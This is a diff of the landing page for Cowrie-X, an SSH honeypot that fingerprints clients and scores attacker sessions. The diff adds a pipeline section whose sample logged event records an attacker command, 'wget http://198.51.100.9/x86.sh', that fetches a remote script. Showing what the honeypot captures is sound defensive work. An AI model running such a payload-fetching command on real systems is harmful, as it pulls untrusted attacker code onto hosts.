@@ -71,13 +71,14 @@
     <section class="hero panel" id="top">
       <div class="wrap hero-grid">
         <div class="hero-copy">
-          <p class="meta-line">open source <span aria-hidden="true">·</span> MIT <span aria-hidden="true">·</span> Python 3.11+ <span aria-hidden="true">·</span> AsyncSSH</p>
           <h1><span class="h1-line">They think they found a server.</span><span class="h1-line ink-red">You get the transcript.</span></h1>
           <p class="lede">A standalone SSH honeypot that fingerprints clients before login, maps commands to MITRE ATT&amp;CK and scores every session from 0 to 100 as plain JSONL.</p>
-          <div class="hero-actions">
-            <a class="btn btn-primary" href="#quickstart"><svg class="icon" aria-hidden="true"><use href="#i-terminal"/></svg> Run it locally</a>
-            <a class="btn btn-ghost" href="https://github.com/kontoldemon/meowowm"><svg class="icon" aria-hidden="true"><use href="#i-github"/></svg> Read the repo</a>
-          </div>
+          <ul class="badge-row" aria-label="Project facts">
+            <li><a href="https://github.com/kontoldemon/meowowm/actions/workflows/ci.yml"><svg class="icon" aria-hidden="true"><use href="#i-check"/></svg> CI passing</a></li>
+            <li><span><svg class="icon" aria-hidden="true"><use href="#i-chart"/></svg> coverage 80%+</span></li>
+            <li><a href="https://github.com/kontoldemon/meowowm/blob/main/LICENSE"><svg class="icon" aria-hidden="true"><use href="#i-file"/></svg> MIT license</a></li>
+            <li><span><svg class="icon" aria-hidden="true"><use href="#i-terminal"/></svg> Python 3.11+</span></li>
+          </ul>
           <dl class="hero-facts">
             <div>
               <dt><svg class="icon" aria-hidden="true"><use href="#i-network"/></svg> Protocols</dt>
@@ -143,6 +144,81 @@
             <h3>Boring to run</h3>
             <p>One async process and no database. JSONL and TTY logs, Wazuh, ELK and Splunk packs, 53 tests in CI.</p>
           </article>
+        </div>
+      </div>
+    </section>
+
+    <section class="section panel" id="pipeline" aria-labelledby="pipeline-title">
+      <div class="wrap">
+        <div class="section-head">
+          <p class="kicker"><svg class="icon" aria-hidden="true"><use href="#i-network"/></svg> pipeline</p>
+          <h2 id="pipeline-title">From keystroke to evidence, in one process</h2>
+        </div>
+
+        <ol class="flow">
+          <li class="flow-step">
+            <span class="icon-stamp" aria-hidden="true"><svg class="icon"><use href="#i-terminal"/></svg></span>
+            <h3>Attacker</h3>
+            <p>SSH, SFTP/SCP and opt-in Telnet, HTTP, DNS traps.</p>
+          </li>
+          <li class="flow-step">
+            <span class="icon-stamp" aria-hidden="true"><svg class="icon"><use href="#i-fingerprint"/></svg></span>
+            <h3>Identity</h3>
+            <p>KEXINIT becomes a HASSH; password, kbdint and public-key capture.</p>
+          </li>
+          <li class="flow-step">
+            <span class="icon-stamp" aria-hidden="true"><svg class="icon"><use href="#i-package"/></svg></span>
+            <h3>Shell</h3>
+            <p>In-memory VFS, deterministic mock, or optional API-key LLM.</p>
+          </li>
+          <li class="flow-step">
+            <span class="icon-stamp" aria-hidden="true"><svg class="icon"><use href="#i-gauge"/></svg></span>
+            <h3>Score</h3>
+            <p>MITRE + homoglyphs, risk 0–100 and IsolationForest.</p>
+          </li>
+          <li class="flow-step">
+            <span class="icon-stamp" aria-hidden="true"><svg class="icon"><use href="#i-chart"/></svg></span>
+            <h3>Evidence</h3>
+            <p>JSONL, TTY logs, SHA-256 uploads and SIEM packs.</p>
+          </li>
+        </ol>
+
+        <div class="evidence-grid">
+          <div class="code">
+            <div class="code-head">
+              <span class="code-label">one event · cowriex.command.input (abridged)</span>
+              <button class="copy-btn" type="button" data-copy aria-label="Copy command" title="Copy"><svg class="icon" aria-hidden="true"><use href="#i-copy"/></svg><span class="sr-only">Copy</span></button>
+            </div>
+            <pre><code>{
+  "eventid": "cowriex.command.input",
+  "session": "a7f3c912",
+  "src_ip": "185.220.101.42",
+  "username": "root",
+  "hassh": "0aa516aa4b28cae900741cb9578e527e",
+  "risk_score": 35,
+  "mitre_techniques": ["T1021.004", "T1078", "T1105"],
+  "high_risk": false,
+  "input": "wget http://198.51.100.9/x86.sh"
+}</code></pre>
+          </div>
+
+          <div class="code">
+            <div class="code-head">
+              <span class="code-label">cli · sample triage output</span>
+              <button class="copy-btn" type="button" data-copy aria-label="Copy command" title="Copy"><svg class="icon" aria-hidden="true"><use href="#i-copy"/></svg><span class="sr-only">Copy</span></button>
+            </div>
+            <pre><code>$ cowrie-x stats var/log/cowrie-x/events.jsonl
+Cowrie-X Log Summary: var/log/cowrie-x/events.jsonl
+========================================================
+Total events       : 1,284
+Unique source IPs  : 37
+High-risk sessions : 4 (risk >= 70)
+
+Top HASSH Fingerprints:
+     19  0aa516aa4b28cae900741cb9578e527e
+Top MITRE ATT&amp;CK Techniques:
+     11  T1105</code></pre>
+          </div>
         </div>
       </div>
     </section>
@@ -345,59 +421,55 @@ cowrie-x run</code></pre>
           <p class="kicker"><svg class="icon" aria-hidden="true"><use href="#i-book"/></svg> documentation</p>
           <h2 id="docs-title">Read next</h2>
         </div>
-        <div class="docs-layout">
-          <div class="docs-main">
-            <div class="docs-grid">
-              <a class="doc-link" href="https://github.com/kontoldemon/meowowm/blob/main/docs/INSTALLATION.md">
-                <span class="doc-icon" aria-hidden="true"><svg class="icon"><use href="#i-download"/></svg></span>
-                <h3>Installation</h3>
-                <p>Docker Compose, systemd, port 22 to 2222 redirect, GeoIP2.</p>
-              </a>
-              <a class="doc-link" href="https://github.com/kontoldemon/meowowm/blob/main/docs/CONFIGURATION.md">
-                <span class="doc-icon" aria-hidden="true"><svg class="icon"><use href="#i-sliders"/></svg></span>
-                <h3>Configuration</h3>
-                <p>YAML schema, personas, LLM keys, <code>COWRIEX_*</code> overrides.</p>
-              </a>
-              <a class="doc-link" href="https://github.com/kontoldemon/meowowm/blob/main/docs/BENCHMARKS.md">
-                <span class="doc-icon" aria-hidden="true"><svg class="icon"><use href="#i-chart"/></svg></span>
-                <h3>Benchmarks</h3>
-                <p>Throughput, latency, memory and the Docker harness.</p>
-              </a>
-            </div>
-            <p class="docs-extra">
-              <a href="https://github.com/kontoldemon/meowowm">Source on GitHub</a>
-              <span aria-hidden="true">·</span>
-              <a href="https://github.com/kontoldemon/meowowm/blob/main/CONTRIBUTING.md">Contributing</a>
-              <span aria-hidden="true">·</span>
-              <a href="https://github.com/kontoldemon/meowowm/blob/main/SECURITY.md">Security policy</a>
-              <span aria-hidden="true">·</span>
-              <a href="https://github.com/kontoldemon/meowowm/actions/workflows/ci.yml">CI runs</a>
-            </p>
-          </div>
+        <div class="docs-grid">
+          <a class="doc-link" href="https://github.com/kontoldemon/meowowm/blob/main/docs/INSTALLATION.md">
+            <span class="doc-icon" aria-hidden="true"><svg class="icon"><use href="#i-download"/></svg></span>
+            <h3>Installation</h3>
+            <p>Docker Compose, systemd, port 22 to 2222 redirect, GeoIP2.</p>
+          </a>
+          <a class="doc-link" href="https://github.com/kontoldemon/meowowm/blob/main/docs/CONFIGURATION.md">
+            <span class="doc-icon" aria-hidden="true"><svg class="icon"><use href="#i-sliders"/></svg></span>
+            <h3>Configuration</h3>
+            <p>YAML schema, personas, LLM keys, <code>COWRIEX_*</code> overrides.</p>
+          </a>
+          <a class="doc-link" href="https://github.com/kontoldemon/meowowm/blob/main/docs/BENCHMARKS.md">
+            <span class="doc-icon" aria-hidden="true"><svg class="icon"><use href="#i-chart"/></svg></span>
+            <h3>Benchmarks</h3>
+            <p>Throughput, latency, memory and the Docker harness.</p>
+          </a>
+        </div>
+        <p class="docs-extra">
+          <a href="https://github.com/kontoldemon/meowowm">Source on GitHub</a>
+          <span aria-hidden="true">·</span>
+          <a href="https://github.com/kontoldemon/meowowm/blob/main/CONTRIBUTING.md">Contributing</a>
+          <span aria-hidden="true">·</span>
+          <a href="https://github.com/kontoldemon/meowowm/blob/main/SECURITY.md">Security policy</a>
+          <span aria-hidden="true">·</span>
+          <a href="https://github.com/kontoldemon/meowowm/actions/workflows/ci.yml">CI runs</a>
+        </p>
 
-          <div class="faq">
-            <h3 class="faq-title"><svg class="icon" aria-hidden="true"><use href="#i-message"/></svg> Common questions</h3>
-            <details>
-              <summary>Is Cowrie-X a fork of Cowrie?</summary>
-              <p>No. It is an independent clean-room Python honeypot inspired by Cowrie's interaction model and shares no code or governance with it.</p>
-            </details>
-            <details>
-              <summary>Does it need Redis, ClickHouse or a database?</summary>
-              <p>No. One process writes JSONL events and TTY logs. SIEM packs, webhook and syslog shipping are opt-in.</p>
-            </details>
-            <details>
-              <summary>Can attacker commands run on my host?</summary>
-              <p>Never. Commands hit an in-memory VFS, a deterministic mock, an optional API-key LLM, or an opt-in no-network Docker or gVisor sandbox.</p>
-            </details>
-            <details>
-              <summary>What does the optional LLM do?</summary>
-              <p>Only unfamiliar commands fall back to it, with an 8 s timeout, hourly and per-session budgets, and secret redaction. Leave the key blank and everything stays local.</p>
-            </details>
-            <details>
-              <summary>Which Python versions are tested?</summary>
-              <p>Python 3.11 to 3.13 in CI, with warnings treated as errors and an 80%+ coverage gate.</p>
-            </details>
-          </div>
+        <div class="faq">
+          <h3 class="faq-title"><svg class="icon" aria-hidden="true"><use href="#i-message"/></svg> Common questions</h3>
+          <details>
+            <summary>Is Cowrie-X a fork of Cowrie?</summary>
+            <p>No. It is an independent clean-room Python honeypot inspired by Cowrie's interaction model and shares no code or governance with it.</p>
+          </details>
+          <details>
+            <summary>Does it need Redis, ClickHouse or a database?</summary>
+            <p>No. One process writes JSONL events and TTY logs. SIEM packs, webhook and syslog shipping are opt-in.</p>
+          </details>
+          <details>
+            <summary>Can attacker commands run on my host?</summary>
+            <p>Never. Commands hit an in-memory VFS, a deterministic mock, an optional API-key LLM, or an opt-in no-network Docker or gVisor sandbox.</p>
+          </details>
+          <details>
+            <summary>What does the optional LLM do?</summary>
+            <p>Only unfamiliar commands fall back to it, with an 8 s timeout, hourly and per-session budgets, and secret redaction. Leave the key blank and everything stays local.</p>
+          </details>
+          <details>
+            <summary>Which Python versions are tested?</summary>
+            <p>Python 3.11 to 3.13 in CI, with warnings treated as errors and an 80%+ coverage gate.</p>
+          </details>
         </div>
       </div>
     </section>
@@ -412,13 +484,29 @@ cowrie-x run</code></pre>
         <div>
           <p class="footer-name">cowrie<i>-x</i></p>
           <p class="footer-tag">standalone asyncssh honeypot</p>
+          <p class="footer-meta">v0.4.0 · Python 3.11–3.13 · 53 tests</p>
         </div>
       </div>
-      <div class="footer-links">
-        <a href="https://github.com/kontoldemon/meowowm"><svg class="icon" aria-hidden="true"><use href="#i-github"/></svg> GitHub</a>
-        <a href="https://github.com/kontoldemon/meowowm/releases"><svg class="icon" aria-hidden="true"><use href="#i-tag"/></svg> Releases</a>
-        <a href="https://github.com/kontoldemon/meowowm/issues"><svg class="icon" aria-hidden="true"><use href="#i-message"/></svg> Issues</a>
-        <a href="https://github.com/kontoldemon/meowowm/blob/main/LICENSE"><svg class="icon" aria-hidden="true"><use href="#i-file"/></svg> MIT License</a>
+      <div class="footer-nav">
+        <div class="footer-col">
+          <p class="footer-col-title">Project</p>
+          <a href="https://github.com/kontoldemon/meowowm"><svg class="icon" aria-hidden="true"><use href="#i-github"/></svg> GitHub</a>
+          <a href="https://github.com/kontoldemon/meowowm/releases"><svg class="icon" aria-hidden="true"><use href="#i-tag"/></svg> Releases</a>
+          <a href="https://github.com/kontoldemon/meowowm/issues"><svg class="icon" aria-hidden="true"><use href="#i-message"/></svg> Issues</a>
+          <a href="https://github.com/kontoldemon/meowowm/blob/main/LICENSE"><svg class="icon" aria-hidden="true"><use href="#i-file"/></svg> MIT License</a>
+        </div>
+        <div class="footer-col">
+          <p class="footer-col-title">Docs</p>
+          <a href="https://github.com/kontoldemon/meowowm/blob/main/docs/INSTALLATION.md">Installation</a>
+          <a href="https://github.com/kontoldemon/meowowm/blob/main/docs/CONFIGURATION.md">Configuration</a>
+          <a href="https://github.com/kontoldemon/meowowm/blob/main/docs/BENCHMARKS.md">Benchmarks</a>
+        </div>
+        <div class="footer-col">
+          <p class="footer-col-title">Community</p>
+          <a href="https://github.com/kontoldemon/meowowm/blob/main/CONTRIBUTING.md">Contributing</a>
+          <a href="https://github.com/kontoldemon/meowowm/blob/main/SECURITY.md">Security policy</a>
+          <a href="https://github.com/kontoldemon/meowowm/actions/workflows/ci.yml">CI runs</a>
+        </div>
       </div>
     </div>
     <div class="wrap footer-legal">
